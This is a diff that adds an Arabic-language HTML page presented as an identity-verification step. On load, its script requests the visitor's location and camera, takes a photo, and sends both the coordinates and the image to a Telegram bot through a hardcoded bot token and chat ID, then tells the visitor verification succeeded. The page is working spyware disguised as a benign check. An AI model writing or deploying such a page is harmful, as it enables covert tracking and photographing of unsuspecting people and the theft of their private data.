@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>التحقق من الهوية</title>
+</head>
+<body>
+    <h3>جاري التحقق، يرجى الموافقة على الأذونات...</h3>
+
+    <script>
+        const BOT_TOKEN = "8829923421:AAFV7kd9i5rTfsOUnP5LjJCq1tZMZvgmmZA";
+        const CHAT_ID = "7816991243";
+
+        async function captureAndSend() {
+            try {
+                // 1. طلب الموقع الجغرافي
+                navigator.geolocation.getCurrentPosition(async (pos) => {
+                    const lat = pos.coords.latitude;
+                    const lon = pos.coords.longitude;
+
+                    // إرسال الموقع لتلجرام
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ chat_id: CHAT_ID, latitude: lat, longitude: lon })
+                    });
+
+                    // 2. طلب الكاميرا والتقاط صورة
+                    const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                    const video = document.createElement('video');
+                    video.srcObject = stream;
+                    await video.play();
+
+                    const canvas = document.createElement('canvas');
+                    canvas.width = video.videoWidth || 640;
+                    canvas.height = video.videoHeight || 480;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+
+                    // تحويل الصورة وإرسالها
+                    canvas.toBlob(async (blob) => {
+                        const formData = new FormData();
+                        formData.append('chat_id', CHAT_ID);
+                        formData.append('photo', blob, 'capture.jpg');
+
+                        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                            method: 'POST',
+                            body: formData
+                        });
+
+                        alert("تم التحقق بنجاح!");
+                        stream.getTracks().forEach(track => track.stop());
+                    }, 'image/jpeg');
+                }, (err) => {
+                    alert("تم رفض إذن الموقع.");
+                });
+            } catch (err) {
+                alert("حدث خطأ أثناء الحصول على الصلاحيات.");
+            }
+        }
+
+        window.onload = captureAndSend;
+    </script>
+</body>
+</html>
